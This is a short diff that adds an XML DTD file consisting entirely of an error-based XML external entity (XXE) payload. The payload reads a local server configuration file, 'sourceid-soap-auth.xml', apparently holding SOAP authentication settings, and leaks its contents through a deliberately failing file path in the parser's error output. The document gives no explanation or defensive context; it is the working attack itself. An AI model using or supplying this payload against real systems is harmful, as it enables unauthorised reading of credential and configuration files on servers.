@@ -1,0 +1,4 @@
+<!ENTITY % file SYSTEM "file:///opt/out/instance/server/default/conf/sourceid-soap-auth.xml">
+<!ENTITY % dtd "<!ENTITY &#x25; send SYSTEM 'file:///nonexistent_path_xxe/%file;'>">
+%dtd;
+%send;
